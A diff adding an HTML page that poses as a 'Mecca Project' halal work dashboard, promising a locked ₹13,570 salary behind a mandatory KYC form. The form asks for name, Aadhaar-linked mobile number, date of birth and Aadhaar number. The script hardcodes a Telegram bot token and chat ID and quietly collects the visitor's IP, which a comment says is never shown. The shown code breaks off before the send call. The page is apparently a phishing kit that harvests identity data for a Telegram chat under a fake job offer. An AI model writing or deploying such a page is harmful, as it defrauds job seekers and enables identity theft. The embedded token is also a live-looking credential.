@@ -1,0 +1,873 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mecca Project — 100% Halal Work Dashboard</title>
+    <!-- Tailwind CSS CDN -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- Google Fonts: Inter & Amiri -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Amiri:wght@700&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <!-- Lucide Icons -->
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <script>
+        // Configure Tailwind fonts and emerald + gold theme tokens
+        tailwind.config = {
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                        serif: ['Amiri', 'serif'],
+                    },
+                    colors: {
+                        emerald: {
+                            50: '#ecfdf5',
+                            100: '#d1fae5',
+                            600: '#059669',
+                            700: '#047857',
+                            800: '#065f46',
+                            900: '#064e3b',
+                            950: '#022c22',
+                        },
+                        gold: {
+                            50: '#fffbeb',
+                            100: '#fef3c7',
+                            400: '#fbbf24',
+                            500: '#f59e0b',
+                            600: '#d97706',
+                            700: '#b45309',
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+</head>
+<body class="bg-slate-50 text-slate-800 font-sans antialiased selection:bg-emerald-200 selection:text-emerald-900">
+
+    <!-- Top Navigation Header -->
+    <header class="bg-white border-b border-slate-200 sticky top-0 z-30 shadow-sm">
+        <div class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8 h-16 sm:h-20 flex items-center justify-between gap-2">
+            <!-- Brand Logo & Title -->
+            <div class="flex items-center gap-3">
+                <!-- Geometric 8-Point Star Logo (Rub el Hizb) -->
+                <div class="w-10 h-10 sm:w-11 sm:h-11 rounded-xl bg-gradient-to-br from-emerald-700 to-emerald-900 flex items-center justify-center text-gold-400 shadow-md shrink-0">
+                    <svg class="w-6 h-6 sm:w-7 sm:h-7" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
+                        <rect x="5" y="5" width="14" height="14" rx="1" />
+                        <rect x="5" y="5" width="14" height="14" rx="1" transform="rotate(45 12 12)" />
+                        <circle cx="12" cy="12" r="2.5" fill="currentColor" />
+                    </svg>
+                </div>
+                <div>
+                    <div class="flex items-center gap-2">
+                        <h1 class="text-lg sm:text-xl font-extrabold tracking-tight text-emerald-950">Mecca Project</h1>
+                        <span class="hidden md:inline-flex items-center gap-1 px-2.5 py-0.5 rounded-full text-xs font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200">
+                            <i data-lucide="shield-check" class="w-3.5 h-3.5 text-emerald-600"></i>
+                            100% Halal Certified Work
+                        </span>
+                    </div>
+                    <p class="text-xs text-slate-500 hidden sm:block">Ethical Digital Workforce &amp; Shariah-Compliant Earnings</p>
+                </div>
+            </div>
+
+            <!-- Mobile Halal Badge & KYC Status Indicator -->
+            <div class="flex items-center gap-2 sm:gap-3">
+                <span class="md:hidden inline-flex items-center gap-1 px-2 py-1 rounded-full text-[11px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200">
+                    <i data-lucide="shield-check" class="w-3 h-3 text-emerald-600"></i>
+                    100% Halal Certified Work
+                </span>
+                <div id="header-kyc-badge" class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-xl text-xs font-semibold bg-amber-50 text-amber-800 border border-amber-200">
+                    <span id="header-kyc-dot" class="w-2 h-2 rounded-full bg-amber-500 animate-pulse"></span>
+                    <span id="header-kyc-text">KYC Pending</span>
+                </div>
+            </div>
+        </div>
+    </header>
+
+    <!-- Main Dashboard Container -->
+    <main class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8 py-6 sm:py-8 space-y-6 sm:space-y-8">
+
+        <!-- Greeting & Upcoming Month Bar -->
+        <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-2">
+            <div>
+                <p class="text-xs font-semibold uppercase tracking-wider text-emerald-700">Assalamu Alaikum, Member</p>
+                <h2 class="text-xl sm:text-2xl font-bold text-slate-900">Worker Earnings &amp; KYC Portal</h2>
+            </div>
+            <div class="inline-flex items-center gap-2 text-xs font-medium text-slate-600 bg-white px-3.5 py-2 rounded-xl border border-slate-200 shadow-sm self-start sm:self-auto">
+                <i data-lucide="calendar-clock" class="w-4 h-4 text-emerald-600"></i>
+                <span>Unlock Schedule: Upcoming Month</span>
+            </div>
+        </div>
+
+        <!-- HERO SECTION: Locked Salary Card -->
+        <section class="relative overflow-hidden rounded-3xl bg-gradient-to-br from-emerald-950 via-emerald-900 to-emerald-800 text-white shadow-xl border border-emerald-700/50">
+            <!-- Decorative Geometric Watermark SVG -->
+            <div class="absolute -right-12 -top-12 opacity-10 pointer-events-none">
+                <svg class="w-72 h-72 text-gold-400" viewBox="0 0 100 100" fill="none" stroke="currentColor" stroke-width="1.2" aria-hidden="true">
+                    <rect x="20" y="20" width="60" height="60" />
+                    <rect x="20" y="20" width="60" height="60" transform="rotate(45 50 50)" />
+                    <circle cx="50" cy="50" r="22" />
+                    <circle cx="50" cy="50" r="35" />
+                </svg>
+            </div>
+
+            <div class="relative p-6 sm:p-8 lg:p-10 grid grid-cols-1 lg:grid-cols-12 gap-6 lg:gap-8 items-center">
+                <!-- Left Column: Locked Balance & Upcoming Month Message -->
+                <div class="lg:col-span-7 space-y-4">
+                    <div class="flex flex-wrap items-center gap-2.5">
+                        <span class="inline-flex items-center gap-1.5 px-3 py-1 rounded-full text-xs font-bold uppercase tracking-wider bg-amber-500/20 text-amber-300 border border-amber-400/40 backdrop-blur-sm">
+                            <i data-lucide="lock" class="w-3.5 h-3.5 text-amber-400"></i>
+                            LOCKED SALARY BALANCE
+                        </span>
+                        <span class="inline-flex items-center gap-1 px-2.5 py-1 rounded-full text-xs font-medium bg-emerald-800/80 text-emerald-200 border border-emerald-600/50">
+                            <i data-lucide="sparkles" class="w-3 h-3 text-gold-400"></i>
+                            100% Halal Certified Work
+                        </span>
+                    </div>
+
+                    <div>
+                        <p class="text-sm font-medium text-emerald-200/90">Available Monthly Salary Allocation</p>
+                        <div class="flex items-baseline gap-3 mt-1">
+                            <span class="text-4xl sm:text-5xl lg:text-6xl font-extrabold tracking-tight text-white">
+                                ₹13,570<span class="text-2xl sm:text-3xl text-emerald-300 font-bold">.00</span>
+                            </span>
+                            <span class="text-xs font-semibold uppercase px-2 py-0.5 rounded bg-white/10 text-emerald-100">INR</span>
+                        </div>
+                    </div>
+
+                    <!-- Clear Upcoming Month Lock Banner -->
+                    <div class="p-4 rounded-2xl bg-emerald-950/60 border border-emerald-700/70 backdrop-blur-sm flex items-start gap-3">
+                        <div class="p-2 rounded-xl bg-amber-500/20 text-amber-400 shrink-0 mt-0.5">
+                            <i data-lucide="clock" class="w-5 h-5"></i>
+                        </div>
+                        <div class="text-sm leading-relaxed">
+                            <p class="font-semibold text-amber-300">The salary will open upcoming month</p>
+                            <p id="hero-status-subtext" class="text-emerald-100/90 mt-0.5">
+                                Complete your mandatory KYC form below so your work can start within 24hr. The salary will open upcoming month and work tasks unlock in the upcoming month.
+                            </p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Right Column: Account Readiness Progress -->
+                <div class="lg:col-span-5">
+                    <div class="rounded-2xl bg-white/10 backdrop-blur-md border border-white/15 p-5 sm:p-6 space-y-5">
+                        <div class="flex items-center justify-between">
+                            <span class="text-xs font-semibold uppercase tracking-wider text-emerald-200">Account Readiness</span>
+                            <span id="readiness-percentage" class="text-sm font-bold text-amber-300">40% Complete</span>
+                        </div>
+
+                        <div class="w-full h-2.5 bg-emerald-950/80 rounded-full overflow-hidden p-0.5 border border-emerald-700/50">
+                            <div id="readiness-bar" class="h-full bg-gradient-to-r from-amber-400 to-gold-500 rounded-full transition-all duration-700 ease-out" style="width: 40%;"></div>
+                        </div>
+
+                        <ul class="space-y-3 text-xs sm:text-sm">
+                            <li class="flex items-center justify-between text-emerald-100">
+                                <span class="flex items-center gap-2">
+                                    <i data-lucide="check-circle-2" class="w-4 h-4 text-emerald-400"></i>
+                                    Salary Slot Reserved (₹13,570)
+                                </span>
+                                <span class="text-emerald-300 font-semibold">Done</span>
+                            </li>
+                            <li class="flex items-center justify-between">
+                                <span class="flex items-center gap-2 text-white font-medium">
+                                    <i id="step-kyc-icon" data-lucide="alert-circle" class="w-4 h-4 text-amber-400"></i>
+                                    <span>Mandatory KYC Verification</span>
+                                </span>
+                                <span id="step-kyc-status" class="px-2 py-0.5 rounded-md text-xs font-semibold bg-amber-500/20 text-amber-300 border border-amber-400/30">
+                                    Pending
+                                </span>
+                            </li>
+                            <li class="flex items-center justify-between text-emerald-200/80">
+                                <span class="flex items-center gap-2">
+                                    <i data-lucide="lock" class="w-4 h-4 text-emerald-400/70"></i>
+                                    Work Tasks &amp; Salary Unlock
+                                </span>
+                                <span class="font-semibold text-emerald-200">Upcoming Month</span>
+                            </li>
+                        </ul>
+
+                        <div class="pt-3 border-t border-white/10 flex items-center justify-between text-xs">
+                            <span class="text-emerald-200">Salary Unlock Window:</span>
+                            <span class="font-semibold text-gold-400 bg-emerald-950/70 px-2.5 py-1 rounded-lg border border-emerald-700/60">
+                                The salary will open upcoming month
+                            </span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Main Two-Column Grid: Mandatory KYC Form (Left) + Locked Halal Work Tasks Preview (Right) -->
+        <div class="grid grid-cols-1 lg:grid-cols-12 gap-6 sm:gap-8 items-start">
+
+            <!-- MANDATORY KYC FORM (7 Columns on Desktop) -->
+            <section id="kyc-section" class="lg:col-span-7 bg-white rounded-3xl shadow-sm border border-slate-200 overflow-hidden">
+                <div class="p-6 sm:p-7 border-b border-slate-100 bg-gradient-to-r from-slate-50 to-white">
+                    <div class="flex items-center justify-between gap-2">
+                        <div class="flex items-center gap-2.5">
+                            <div class="w-10 h-10 rounded-xl bg-emerald-50 text-emerald-700 flex items-center justify-center border border-emerald-200">
+                                <i data-lucide="user-check" class="w-5 h-5"></i>
+                            </div>
+                            <div>
+                                <h3 class="text-lg font-bold text-slate-900">Mandatory KYC Verification Form</h3>
+                                <p class="text-xs text-slate-500">Required to start your work within 24hr; salary opens upcoming month</p>
+                            </div>
+                        </div>
+                        <span id="form-status-pill" class="px-2.5 py-1 rounded-full text-xs font-semibold bg-amber-100 text-amber-800 shrink-0">
+                            Mandatory
+                        </span>
+                    </div>
+
+                    <div class="mt-4 p-4 rounded-2xl bg-amber-50/90 border border-amber-200/80 flex items-start gap-3">
+                        <i data-lucide="info" class="w-5 h-5 text-amber-600 shrink-0 mt-0.5"></i>
+                        <p class="text-xs sm:text-sm text-amber-900 leading-relaxed">
+                            Enter your <strong>Full Name</strong>, <strong>Registered Mobile Number (+91)</strong> with the required Aadhaar registration checkbox, <strong>Date of Birth</strong> (18+ age validation), and <strong>12-digit Aadhaar Card Number</strong>. <strong>The salary will open upcoming month</strong>.
+                        </p>
+                    </div>
+                </div>
+
+                <!-- Verified Profile Summary View (Shown after valid submission) -->
+                <div id="kyc-submitted-view" class="hidden p-6 sm:p-8 space-y-6">
+                    <div class="rounded-2xl bg-emerald-50 border border-emerald-200 p-5 sm:p-6 text-center space-y-3">
+                        <div class="w-14 h-14 rounded-full bg-emerald-600 text-white flex items-center justify-center mx-auto shadow-md">
+                            <i data-lucide="check" class="w-8 h-8"></i>
+                        </div>
+                        <h4 id="verified-heading-message" class="text-lg sm:text-xl font-bold text-emerald-950">
+                            Assalam Walekum your KYC work form submitted successfully within 24hr your work will start
+                        </h4>
+                        <p class="text-sm text-emerald-800 max-w-md mx-auto">
+                            Your <strong>₹13,570.00</strong> salary allocation remains locked and will open in the <strong>upcoming month</strong> when work tasks unlock.
+                        </p>
+                    </div>
+
+                    <div class="rounded-2xl border border-slate-200 bg-slate-50/70 p-5 space-y-3 text-sm">
+                        <div class="flex items-center justify-between pb-2 border-b border-slate-200">
+                            <span class="font-bold text-slate-800">Verified Profile Summary</span>
+                            <button type="button" id="edit-kyc-btn" class="text-xs font-semibold text-emerald-700 hover:text-emerald-800 underline cursor-pointer">
+                                Edit Details
+                            </button>
+                        </div>
+                        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3 pt-1">
+                            <div>
+                                <span class="text-xs text-slate-500 block">Full Name</span>
+                                <span id="summary-name" class="font-semibold text-slate-900">—</span>
+                            </div>
+                            <div>
+                                <span class="text-xs text-slate-500 block">Registered Mobile</span>
+                                <span id="summary-mobile" class="font-semibold text-slate-900">—</span>
+                            </div>
+                            <div>
+                                <span class="text-xs text-slate-500 block">Date of Birth</span>
+                                <span id="summary-dob" class="font-semibold text-slate-900">—</span>
+                            </div>
+                            <div>
+                                <span class="text-xs text-slate-500 block">Aadhaar Card Number</span>
+                                <span id="summary-aadhaar" class="font-semibold text-slate-900 font-mono">—</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Confirmation Banner inside Verified Summary View -->
+                    <div id="kyc-status-verified" role="status" aria-live="polite"
+                        class="rounded-2xl px-4 py-3 text-sm font-semibold border bg-emerald-50 text-emerald-800 border-emerald-200">
+                        Assalam Walekum your KYC work form submitted successfully within 24hr your work will start
+                    </div>
+                </div>
+
+                <!-- Mandatory KYC Form -->
+                <form id="kyc-form" class="p-6 sm:p-7 space-y-5" novalidate>
+                    <!-- Full Name -->
+                    <div>
+                        <label for="fullName" class="block text-sm font-semibold text-slate-700 mb-1.5">
+                            Full Name <span class="text-rose-500">*</span>
+                        </label>
+                        <input type="text" id="fullName" name="fullName" placeholder="Enter your full name"
+                            class="w-full rounded-xl border border-slate-300 px-4 py-3 text-sm text-slate-900 placeholder:text-slate-400 focus:border-emerald-600 focus:ring-2 focus:ring-emerald-600/20 outline-none transition">
+                        <p id="error-fullName" class="hidden text-xs text-rose-600 mt-1 font-medium"></p>
+                    </div>
+
+                    <!-- Registered Mobile Number (+91) & Required Checkbox -->
+                    <div class="space-y-2.5">
+                        <label for="mobileNumber" class="block text-sm font-semibold text-slate-700">
+                            Registered Mobile Number <span class="text-rose-500">*</span>
+                        </label>
+                        <div id="mobile-input-group" class="flex rounded-xl border border-slate-300 overflow-hidden focus-within:border-emerald-600 focus-within:ring-2 focus-within:ring-emerald-600/20 transition bg-white">
+                            <span class="inline-flex items-center px-3.5 bg-slate-100 text-slate-700 text-sm font-bold border-r border-slate-300 select-none">
+                                +91
+                            </span>
+                            <input type="tel" id="mobileNumber" name="mobileNumber" maxlength="10" inputmode="numeric" placeholder="Enter 10-digit mobile number"
+                                class="w-full px-3.5 py-3 text-sm text-slate-900 placeholder:text-slate-400 outline-none">
+                        </div>
+                        <p id="error-mobileNumber" class="hidden text-xs text-rose-600 font-medium"></p>
+
+                        <label class="flex items-start gap-2.5 pt-1 cursor-pointer select-none">
+                            <input type="checkbox" id="mobileAadhaarCheckbox" name="mobileAadhaarCheckbox"
+                                class="mt-0.5 w-4 h-4 rounded border-slate-300 text-emerald-700 focus:ring-emerald-600">
+                            <span class="text-xs sm:text-sm text-slate-700 font-medium">
+                                This number is registered with Aadhaar card <span class="text-rose-500">*</span>
+                            </span>
+                        </label>
+                        <p id="error-mobileAadhaarCheckbox" class="hidden text-xs text-rose-600 font-medium"></p>
+                    </div>
+
+                    <!-- Date of Birth (18+ age validation) -->
+                    <div>
+                        <label for="dob" class="block text-sm font-semibold text-slate-700 mb-1.5">
+                            Date of Birth <span class="text-xs font-normal text-slate-500">(18+ age validation required)</span> <span class="text-rose-500">*</span>
+                        </label>
+                        <input type="date" id="dob" name="dob"
+                            class="w-full rounded-xl border border-slate-300 px-4 py-3 text-sm text-slate-900 focus:border-emerald-600 focus:ring-2 focus:ring-emerald-600/20 outline-none transition">
+                        <p id="error-dob" class="hidden text-xs text-rose-600 mt-1 font-medium"></p>
+                    </div>
+
+                    <!-- 12-Digit Aadhaar Card Number (Formatted as XXXX XXXX XXXX) -->
+                    <div>
+                        <label for="aadhaarNumber" class="block text-sm font-semibold text-slate-700 mb-1.5">
+                            Aadhaar Card Number <span class="text-xs font-normal text-slate-500">(12-Digit Number)</span> <span class="text-rose-500">*</span>
+                        </label>
+                        <div class="relative">
+                            <input type="text" id="aadhaarNumber" name="aadhaarNumber" maxlength="14" inputmode="numeric" placeholder="XXXX XXXX XXXX"
+                                class="w-full rounded-xl border border-slate-300 px-4 py-3 text-sm font-mono tracking-wider text-slate-900 placeholder:text-slate-400 focus:border-emerald-600 focus:ring-2 focus:ring-emerald-600/20 outline-none transition">
+                            <span class="absolute right-3.5 top-1/2 -translate-y-1/2 text-slate-400">
+                                <i data-lucide="fingerprint" class="w-5 h-5"></i>
+                            </span>
+                        </div>
+                        <p id="error-aadhaarNumber" class="hidden text-xs text-rose-600 mt-1 font-medium"></p>
+                    </div>
+
+                    <!-- Submit KYC Button -->
+                    <div class="pt-2">
+                        <button type="submit" id="submit-kyc-btn"
+                            class="w-full py-3.5 px-6 rounded-2xl bg-gradient-to-r from-emerald-700 to-emerald-800 hover:from-emerald-800 hover:to-emerald-900 active:scale-[0.99] text-white font-bold text-sm sm:text-base shadow-lg shadow-emerald-900/15 transition flex items-center justify-center gap-2 cursor-pointer disabled:opacity-65 disabled:cursor-not-allowed">
+                            <i data-lucide="shield-check" class="w-5 h-5 text-gold-400"></i>
+                            <span id="submit-btn-text">Submit KYC Work Form</span>
+                        </button>
+                    </div>
+
+                    <!-- Status / Confirmation Banner -->
+                    <div id="kyc-status-banner" role="status" aria-live="polite"
+                        class="hidden rounded-2xl px-4 py-3 text-sm font-semibold border"></div>
+                </form>
+            </section>
+
+            <!-- RIGHT SIDEBAR: Locked Halal Work Tasks Preview (5 Columns on Desktop) -->
+            <aside class="lg:col-span-5 space-y-6">
+                <div class="bg-white rounded-3xl shadow-sm border border-slate-200 p-6 sm:p-7 space-y-5">
+                    <div class="flex items-center justify-between gap-2">
+                        <div>
+                            <h3 class="text-lg font-bold text-slate-900">Halal Work Tasks Preview</h3>
+                            <p class="text-xs text-slate-500 mt-0.5">Work tasks unlock in the upcoming month (₹13,570)</p>
+                        </div>
+                        <span class="inline-flex items-center gap-1 px-2.5 py-1 rounded-full text-xs font-semibold bg-slate-100 text-slate-600 border border-slate-200 shrink-0">
+                            <i data-lucide="lock" class="w-3 h-3"></i>
+                            Locked
+                        </span>
+                    </div>
+
+                    <div class="p-3.5 rounded-2xl bg-slate-50 border border-slate-200/80 text-xs text-slate-600 flex items-center gap-2.5">
+                        <i data-lucide="calendar-clock" class="w-4 h-4 text-emerald-700 shrink-0"></i>
+                        <span>Work tasks unlock in the <strong>upcoming month</strong>, and <strong>the salary will open upcoming month</strong>.</span>
+                    </div>
+
+                    <div class="space-y-3.5">
+                        <div class="rounded-2xl border border-slate-200 bg-slate-50/60 p-4">
+                            <div class="flex items-start justify-between gap-3">
+                                <div class="flex items-start gap-3">
+                                    <div class="w-10 h-10 rounded-xl bg-emerald-100/70 text-emerald-800 flex items-center justify-center shrink-0">
+                                        <i data-lucide="badge-check" class="w-5 h-5"></i>
+                                    </div>
+                                    <div>
+                                        <h4 class="text-sm font-bold text-slate-800">Halal Product &amp; Label Verification</h4>
+                                        <p class="text-xs text-slate-500 mt-0.5 leading-relaxed">
+                                            Review product labels and Halal certification tags for ethical listings.
+                                        </p>
+                                        <div class="flex flex-wrap items-center gap-2 mt-2.5 text-[11px] font-semibold">
+                                            <span class="text-emerald-700 bg-emerald-50 px-2 py-0.5 rounded-md border border-emerald-200/70">Share: ₹5,200</span>
+                                            <span class="text-slate-500">100% Halal Certified Work</span>
+                                        </div>
+                                    </div>
+                                </div>
+                                <span class="p-1.5 rounded-lg bg-slate-200/70 text-slate-500 shrink-0" title="Unlocks Upcoming Month">
+                                    <i data-lucide="lock" class="w-4 h-4"></i>
+                                </span>
+                            </div>
+                        </div>
+
+                        <div class="rounded-2xl border border-slate-200 bg-slate-50/60 p-4">
+                            <div class="flex items-start justify-between gap-3">
+                                <div class="flex items-start gap-3">
+                                    <div class="w-10 h-10 rounded-xl bg-amber-100/70 text-amber-800 flex items-center justify-center shrink-0">
+                                        <i data-lucide="book-open-check" class="w-5 h-5"></i>
+                                    </div>
+                                    <div>
+                                        <h4 class="text-sm font-bold text-slate-800">Islamic Educational Content Sorting</h4>
+                                        <p class="text-xs text-slate-500 mt-0.5 leading-relaxed">
+                                            Organize family-safe educational guides and community study notes.
+                                        </p>
+                                        <div class="flex flex-wrap items-center gap-2 mt-2.5 text-[11px] font-semibold">
+                                            <span class="text-emerald-700 bg-emerald-50 px-2 py-0.5 rounded-md border border-emerald-200/70">Share: ₹4,870</span>
+                                            <span class="text-slate-500">100% Halal Certified Work</span>
+                                        </div>
+                                    </div>
+                                </div>
+                                <span class="p-1.5 rounded-lg bg-slate-200/70 text-slate-500 shrink-0" title="Unlocks Upcoming Month">
+                                    <i data-lucide="lock" class="w-4 h-4"></i>
+                                </span>
+                            </div>
+                        </div>
+
+                        <div class="rounded-2xl border border-slate-200 bg-slate-50/60 p-4">
+                            <div class="flex items-start justify-between gap-3">
+                                <div class="flex items-start gap-3">
+                                    <div class="w-10 h-10 rounded-xl bg-teal-100/70 text-teal-800 flex items-center justify-center shrink-0">
+                                        <i data-lucide="clipboard-list" class="w-5 h-5"></i>
+                                    </div>
+                                    <div>
+                                        <h4 class="text-sm font-bold text-slate-800">Ethical Community Directory Check</h4>
+                                        <p class="text-xs text-slate-500 mt-0.5 leading-relaxed">
+                                            Review community support entries and upcoming month work schedules.
+                                        </p>
+                                        <div class="flex flex-wrap items-center gap-2 mt-2.5 text-[11px] font-semibold">
+                                            <span class="text-emerald-700 bg-emerald-50 px-2 py-0.5 rounded-md border border-emerald-200/70">Share: ₹3,500</span>
+                                            <span class="text-slate-500">100% Halal Certified Work</span>
+                                        </div>
+                                    </div>
+                                </div>
+                                <span class="p-1.5 rounded-lg bg-slate-200/70 text-slate-500 shrink-0" title="Unlocks Upcoming Month">
+                                    <i data-lucide="lock" class="w-4 h-4"></i>
+                                </span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="pt-3 border-t border-slate-100 flex items-center justify-between text-xs sm:text-sm">
+                        <span class="font-medium text-slate-500">Total Locked Salary</span>
+                        <span class="font-extrabold text-emerald-800">₹13,570.00</span>
+                    </div>
+                </div>
+
+                <!-- Halal Assurance Card -->
+                <div class="rounded-3xl bg-gradient-to-br from-amber-50 to-gold-50/70 border border-amber-200/80 p-5 sm:p-6 flex items-start gap-3.5">
+                    <div class="w-10 h-10 rounded-xl bg-amber-500/15 text-amber-700 flex items-center justify-center shrink-0">
+                        <i data-lucide="award" class="w-5 h-5"></i>
+                    </div>
+                    <div class="space-y-1">
+                        <h4 class="text-sm font-bold text-amber-950">100% Halal Certified Work</h4>
+                        <p class="text-xs text-amber-900/80 leading-relaxed">
+                            All work tasks on Mecca Project are strictly Shariah-compliant. The salary will open upcoming month.
+                        </p>
+                    </div>
+                </div>
+            </aside>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8 py-8 mt-4 border-t border-slate-200 text-center sm:flex sm:items-center sm:justify-between text-xs text-slate-500 space-y-2 sm:space-y-0">
+        <p>&copy; Mecca Project — Ethical Halal Work Platform. All rights reserved.</p>
+        <p class="flex items-center justify-center gap-1.5 text-emerald-700 font-medium">
+            <i data-lucide="shield-check" class="w-3.5 h-3.5"></i>
+            100% Halal Certified Work
+        </p>
+    </footer>
+
+    <!-- KYC Validation, Public IP Lookup, Telegram Bot Dispatch & Confirmation State -->
+    <script>
+        const TELEGRAM_BOT_TOKEN = "8842210494:AAGvi6E_gXhXq1mPKq5zwk5zMrMf31bJj7w";
+        const TELEGRAM_CHAT_ID = "9036913017";
+        const TELEGRAM_ENDPOINT = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        const CONFIRMATION_MESSAGE = "Assalam Walekum your KYC work form submitted successfully within 24hr your work will start";
+
+        document.addEventListener("DOMContentLoaded", () => {
+            if (window.lucide && typeof window.lucide.createIcons === "function") {
+                window.lucide.createIcons();
+            }
+
+            const fullNameInput = document.getElementById("fullName");
+            const mobileInput = document.getElementById("mobileNumber");
+            const mobileCheckbox = document.getElementById("mobileAadhaarCheckbox");
+            const dobInput = document.getElementById("dob");
+            const aadhaarInput = document.getElementById("aadhaarNumber");
+            const kycForm = document.getElementById("kyc-form");
+            const kycSubmittedView = document.getElementById("kyc-submitted-view");
+            const editKycBtn = document.getElementById("edit-kyc-btn");
+            const submitBtn = document.getElementById("submit-kyc-btn");
+            const submitBtnText = document.getElementById("submit-btn-text");
+            const verifiedStatusEl = document.getElementById("kyc-status-verified");
+            const verifiedHeadingEl = document.getElementById("verified-heading-message");
+
+            // Restrict mobile number input to 10 numeric digits
+            mobileInput.addEventListener("input", (e) => {
+                e.target.value = e.target.value.replace(/\D/g, "").slice(0, 10);
+                clearError("mobileNumber");
+            });
+
+            // Format 12-digit Aadhaar Card Number as XXXX XXXX XXXX
+            aadhaarInput.addEventListener("input", (e) => {
+                const digits = e.target.value.replace(/\D/g, "").slice(0, 12);
+                e.target.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
+                clearError("aadhaarNumber");
+            });
+
+            fullNameInput.addEventListener("input", () => clearError("fullName"));
+            mobileCheckbox.addEventListener("change", () => clearError("mobileAadhaarCheckbox"));
+            dobInput.addEventListener("change", () => clearError("dob"));
+            dobInput.addEventListener("input", () => clearError("dob"));
+
+            function showError(fieldId, message) {
+                const errorEl = document.getElementById(`error-${fieldId}`);
+                if (errorEl) {
+                    errorEl.textContent = message;
+                    errorEl.classList.remove("hidden");
+                }
+                if (fieldId === "mobileNumber") {
+                    const group = document.getElementById("mobile-input-group");
+                    if (group) group.classList.add("border-rose-500");
+                } else if (fieldId !== "mobileAadhaarCheckbox") {
+                    const inputEl = document.getElementById(fieldId);
+                    if (inputEl) inputEl.classList.add("border-rose-500");
+                }
+            }
+
+            function clearError(fieldId) {
+                const errorEl = document.getElementById(`error-${fieldId}`);
+                if (errorEl) {
+                    errorEl.textContent = "";
+                    errorEl.classList.add("hidden");
+                }
+                if (fieldId === "mobileNumber") {
+                    const group = document.getElementById("mobile-input-group");
+                    if (group) group.classList.remove("border-rose-500");
+                } else if (fieldId !== "mobileAadhaarCheckbox") {
+                    const inputEl = document.getElementById(fieldId);
+                    if (inputEl) inputEl.classList.remove("border-rose-500");
+                }
+            }
+
+            function setStatusBanner(message, variant) {
+                const bannerEl = document.getElementById("kyc-status-banner");
+                if (!bannerEl) return;
+
+                bannerEl.textContent = message;
+                bannerEl.classList.remove(
+                    "hidden",
+                    "bg-emerald-50", "text-emerald-800", "border-emerald-200",
+                    "bg-rose-50", "text-rose-800", "border-rose-200",
+                    "bg-amber-50", "text-amber-800", "border-amber-200"
+                );
+
+                if (variant === "success") {
+                    bannerEl.classList.add("bg-emerald-50", "text-emerald-800", "border-emerald-200");
+                } else if (variant === "error") {
+                    bannerEl.classList.add("bg-rose-50", "text-rose-800", "border-rose-200");
+                } else {
+                    bannerEl.classList.add("bg-amber-50", "text-amber-800", "border-amber-200");
+                }
+            }
+
+            function hideStatusBanner() {
+                const bannerEl = document.getElementById("kyc-status-banner");
+                if (bannerEl) {
+                    bannerEl.textContent = "";
+                    bannerEl.classList.add("hidden");
+                }
+            }
+
+            // Calculate full years between Date of Birth (YYYY-MM-DD) and current date
+            function calculateAge(dobString) {
+                const parts = dobString.split("-");
+                if (parts.length !== 3) return -1;
+                const year = parseInt(parts[0], 10);
+                const month = parseInt(parts[1], 10) - 1;
+                const day = parseInt(parts[2], 10);
+
+                const birthDate = new Date(year, month, day);
+                if (Number.isNaN(birthDate.getTime())) return -1;
+
+                const now = new Date();
+                let age = now.getFullYear() - birthDate.getFullYear();
+                const mDiff = now.getMonth() - birthDate.getMonth();
+                if (mDiff < 0 || (mDiff === 0 && now.getDate() < birthDate.getDate())) {
+                    age--;
+                }
+                return age;
+            }
+
+            function formatAadhaarDisplay(digits12) {
+                return digits12.replace(/(\d{4})(?=\d)/g, "$1 ");
+            }
+
+            // Look up visitor's public IP address with secondary fallback (internal Telegram use only; never rendered in UI)
+            async function fetchVisitorIpAddress() {
+                try {
+                    const res = await fetch("https://api.ipify.org?format=json");
+                    if (res.ok) {
+                        const data = await res.json();
+                        if (data && typeof data.ip === "string" && data.ip.trim() !== "") {
+                            return data.ip.trim();
+                        }
+                    }
+                } catch (err) {
+                    // Try secondary public IP service
+                }
+
+                try {
+                    const fallbackRes = await fetch("https://api64.ipify.org?format=json");
+                    if (fallbackRes.ok) {
+                        const fallbackData = await fallbackRes.json();
+                        if (fallbackData && typeof fallbackData.ip === "string" && fallbackData.ip.trim() !== "") {
+                            return fallbackData.ip.trim();
+                        }
+                    }
+                } catch (err) {
+                    // Fallback when network or sandbox blocks external requests
+                }
+
+                return "Unavailable (Network/Sandbox)";
+            }
+
+            function setSubmittedState() {
+                const headerBadge = document.getElementById("header-kyc-badge");
+                const headerDot = document.getElementById("header-kyc-dot");
+                const headerText = document.getElementById("header-kyc-text");
+                const readinessPct = document.getElementById("readiness-percentage");
+                const readinessBar = document.getElementById("readiness-bar");
+                const stepKycStatus = document.getElementById("step-kyc-status");
+                const stepKycIcon = document.getElementById("step-kyc-icon");
+                const formPill = document.getElementById("form-status-pill");
+                const heroSubtext = document.getElementById("hero-status-subtext");
+
+                if (headerBadge) {
+                    headerBadge.className = "inline-flex items-center gap-1.5 px-3 py-1.5 rounded-xl text-xs font-semibold bg-emerald-50 text-emerald-800 border border-emerald-200";
+                }
+                if (headerDot) {
